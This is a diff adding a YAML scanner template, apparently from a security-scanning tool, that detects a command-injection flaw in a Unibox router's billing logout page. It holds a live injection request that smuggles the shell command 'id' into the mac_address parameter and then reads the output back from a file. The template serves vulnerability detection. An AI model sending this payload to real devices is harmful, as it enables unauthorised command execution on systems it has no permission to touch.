@@ -1,0 +1,75 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2257
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /billing/logout.php?logout_user=1&mac_address=;id>11.txt
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第1步：原始请求（探针/回读）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /billing/11.txt
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：原始请求（探针/回读）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: uid=
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Unibox路由器 billinglogout.php 命令执行漏洞
+    Description: |-
+      两步验证：第 1 步发送探测请求，第 2 步回读结果，响应中出现标记串 uid= 即判定。
+      回读路径变化、需要鉴权或目标做了隔离时漏报；命中后建议人工复核。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: Unibox路由器 billinglogout.php 命令执行漏洞.
+  en:
+    Name: Unibox Exploitation (Response Signature)
+    Description: |-
+      Two-step verification: step 1 sends the probe, step 2 reads the result back; the marker uid= in the response confirms it.
+      Misses when the read-back path changes or the endpoint requires authentication.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Unibox
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
